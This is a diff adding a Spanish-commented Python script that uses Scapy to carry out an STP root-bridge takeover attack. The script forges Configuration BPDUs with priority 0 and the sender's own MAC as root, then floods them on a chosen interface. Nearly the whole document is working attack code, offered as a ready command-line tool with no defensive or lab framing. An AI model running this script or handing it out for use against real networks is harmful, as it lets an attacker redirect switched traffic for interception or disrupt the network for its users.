@@ -1,0 +1,77 @@
+ #!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+from scapy.all import *
+import time
+import argparse
+import sys
+
+def build_stp_bpdu(priority, mac_root, mac_src):
+    """
+    Construye un BPDU de Configuración STP (Topology Change).
+    """
+    # Encapsulado Ethernet: destino 01:80:C2:00:00:00 (multicast STP)
+    pkt = Ether(dst="01:80:C2:00:00:00", src=mac_src) / \
+          LLC(dsap=0x42, ssap=0x42, ctrl=0x03) / \
+          STP(
+              proto=0x0000,
+              version=0x00,
+              bpdutype=0x00,      # Configuration BPDU
+              bpduflags=0x00,     # No TC, no TCA
+              rootid=priority,
+              rootmac=mac_root,
+              pathcost=0,
+              bridgeid=priority,
+              bridgemac=mac_root,
+              portid=0x8001,
+              age=0,
+              maxage=20,
+              hellotime=2,
+              fwddelay=15
+          )
+    return pkt
+
+def claim_root_bridge(interface, priority, count, interval):
+    """
+    Envía BPDUs para reclamar ser el puente raíz.
+    """
+    # Obtener MAC de la interfaz
+    try:
+        mac_src = get_if_hwaddr(interface)
+    except Exception as e:
+        print(f"[-] Error al obtener MAC de la interfaz {interface}: {e}")
+        sys.exit(1)
+
+    # Construir BPDU
+    pkt = build_stp_bpdu(priority, mac_src, mac_src)
+
+    print(f"[*] Interfaz: {interface}")
+    print(f"[*] MAC origen: {mac_src}")
+    print(f"[*] Prioridad STP: {priority}")
+    print(f"[*] Enviando {count} BPDU(s) cada {interval} segundos...")
+
+    # Enviar paquetes
+    for i in range(count):
+        sendp(pkt, iface=interface, verbose=False)
+        print(f"[+] BPDU #{i+1} enviado")
+        time.sleep(interval)
+
+    print("[*] Ataque completado.")
+
+def main():
+    parser = argparse.ArgumentParser(description="STP Claim Root Bridge Attack con Scapy")
+    parser.add_argument("-i", "--interface", required=True, help="Interfaz de red a usar")
+    parser.add_argument("-p", "--priority", type=int, default=0, help="Prioridad STP (default: 0, la más baja)")
+    parser.add_argument("-c", "--count", type=int, default=5, help="Número de BPDU a enviar (default: 5)")
+    parser.add_argument("-t", "--interval", type=int, default=1, help="Intervalo entre envíos en segundos (default: 1)")
+    args = parser.parse_args()
+
+    # Validar prioridad STP (múltiplo de 4096)
+    if args.priority % 4096 != 0:
+        print("[-] La prioridad STP debe ser un múltiplo de 4096 (0, 4096, 8192, ...)")
+        sys.exit(1)
+
+    claim_root_bridge(args.interface, args.priority, args.count, args.interval)
+
+if __name__ == "__main__":
+    main()
